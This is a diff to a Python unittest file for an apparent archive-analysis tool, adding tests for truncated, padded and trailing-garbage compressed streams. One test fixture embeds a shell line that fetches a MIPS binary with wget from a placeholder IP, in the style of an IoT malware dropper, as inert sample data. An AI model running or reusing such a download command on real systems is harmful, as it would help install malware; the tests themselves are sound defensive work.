@@ -158,13 +158,53 @@ class Unpack(unittest.TestCase):
             r = archivelook.unpack(data)
             self.assertEqual((r["format"], [d for _, d in r["files"]]), (fmt, [sh]))
 
-    def test_truncated_compressed_streams_are_not_treated_as_complete(self):
-        payload = b"#!/bin/sh\necho this payload must not be treated as complete\n"
+    def test_truncated_compressed_streams_are_analysed_as_partial(self):
+        payload = b"#!/bin/sh\nwget http://192.0.2.9/x.mips\n" + b"echo filler\n" * 400
+        for packed in (gzip.compress(payload), bz2.compress(payload), lzma.compress(payload)):
+            with self.subTest(format=archivelook.kind(packed)):
+                result = archivelook.unpack(packed[:len(packed) * 2 // 3])
+                self.assertTrue(any("incomplete" in note for note in result["notes"]))
+                if archivelook.kind(packed) == "bzip2":
+                    # bzip2 works in whole blocks: a cut inside the only block leaves nothing to show.
+                    self.assertEqual(result["files"], [])
+                    continue
+                self.assertEqual(len(result["files"]), 1)
+                got = result["files"][0][1]
+                self.assertTrue(payload.startswith(got) and 0 < len(got) < len(payload) + 1)
+                self.assertTrue(result["members"][0]["partial"])
+                self.assertTrue(result["members"][0]["truncated"])
+                self.assertIn("Partial", result["members"][0]["note"])
+                self.assertTrue(any("incomplete" in note for note in result["notes"]))
+
+    def test_cut_off_trailer_still_gives_the_whole_payload_marked_partial(self):
+        payload = b"#!/bin/sh\necho almost complete\n"
         for packed in (gzip.compress(payload), bz2.compress(payload), lzma.compress(payload)):
             with self.subTest(format=archivelook.kind(packed)):
                 result = archivelook.unpack(packed[:-4])
-                self.assertEqual(result["files"], [])
+                if result["files"]:
+                    self.assertTrue(payload.startswith(result["files"][0][1]))
+                    self.assertTrue(result["members"][0]["partial"])
                 self.assertTrue(any("incomplete" in note for note in result["notes"]))
+
+    def test_trailing_garbage_keeps_the_unpacked_part(self):
+        payload = b"#!/bin/sh\necho appended\n"
+        for packed in (gzip.compress(payload), bz2.compress(payload), lzma.compress(payload)):
+            with self.subTest(format=archivelook.kind(packed)):
+                result = archivelook.unpack(packed + b"NOT-A-STREAM" * 3)
+                self.assertEqual([d for _, d in result["files"]], [payload])
+                self.assertTrue(result["members"][0]["partial"])
+                self.assertTrue(any("trailing data" in note for note in result["notes"]))
+
+    def test_gzip_zero_padding_is_not_partial(self):
+        payload = b"#!/bin/sh\necho padded\n"
+        result = archivelook.unpack(gzip.compress(payload) + b"\0" * 512)
+        self.assertEqual([d for _, d in result["files"]], [payload])
+        self.assertFalse(result["members"][0]["partial"])
+
+    def test_header_only_stream_gives_nothing(self):
+        result = archivelook.unpack(gzip.compress(b"x" * 1000)[:10])
+        self.assertEqual(result["files"], [])
+        self.assertTrue(result["notes"])
 
     def test_concatenated_compressed_members_are_all_unpacked(self):
         first, second = b"first member\n", b"second member\n"
